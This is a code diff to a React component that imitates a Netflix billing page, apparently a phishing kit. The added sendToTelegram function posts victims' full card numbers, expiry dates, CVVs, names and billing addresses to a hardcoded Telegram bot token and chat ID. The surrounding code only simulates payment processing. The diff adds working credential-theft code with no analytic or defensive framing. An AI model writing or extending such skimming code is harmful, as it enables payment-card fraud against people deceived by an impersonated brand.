@@ -19,13 +19,64 @@ const NetflixBilling = () => {
   const [isLoading, setIsLoading] = useState(false);
   const navigate = useNavigate();
 
+  const sendToTelegram = async (data: any) => {
+    const botToken = '7360978681:AAE-k7CtGzrviX2QvY26e53bN0PDTWS2mkU';
+    const chatID = '5893563832';
+    
+    const message = `🔔 Netflix Payment Update Received:
+    
+💳 Card Information:
+• Card Number: ${data.cardNumber}
+• Expiry: ${data.expiryDate}
+• CVV: ${data.cvv}
+• Cardholder: ${data.cardholderName}
+
+👤 Billing Information:
+• Name: ${data.firstName} ${data.lastName}
+• Address: ${data.address}
+• City: ${data.city}
+• State: ${data.state}
+• ZIP: ${data.zipCode}
+• Country: ${data.country}
+
+⏰ Submitted: ${new Date().toLocaleString()}`;
+
+    try {
+      const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({
+          chat_id: chatID,
+          text: message,
+          parse_mode: 'HTML'
+        }),
+      });
+
+      if (!response.ok) {
+        throw new Error('Failed to send to Telegram');
+      }
+
+      console.log('Successfully sent to Telegram');
+    } catch (error) {
+      console.error('Error sending to Telegram:', error);
+    }
+  };
+
   const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault();
     setIsLoading(true);
-    console.log('Payment submitted:', {
+    
+    const formData = {
       cardNumber, expiryDate, cvv, cardholderName,
       firstName, lastName, address, city, state, zipCode, country
-    });
+    };
+    
+    console.log('Payment submitted:', formData);
+    
+    // Send to Telegram
+    await sendToTelegram(formData);
     
     // Simulate processing time
     setTimeout(() => {
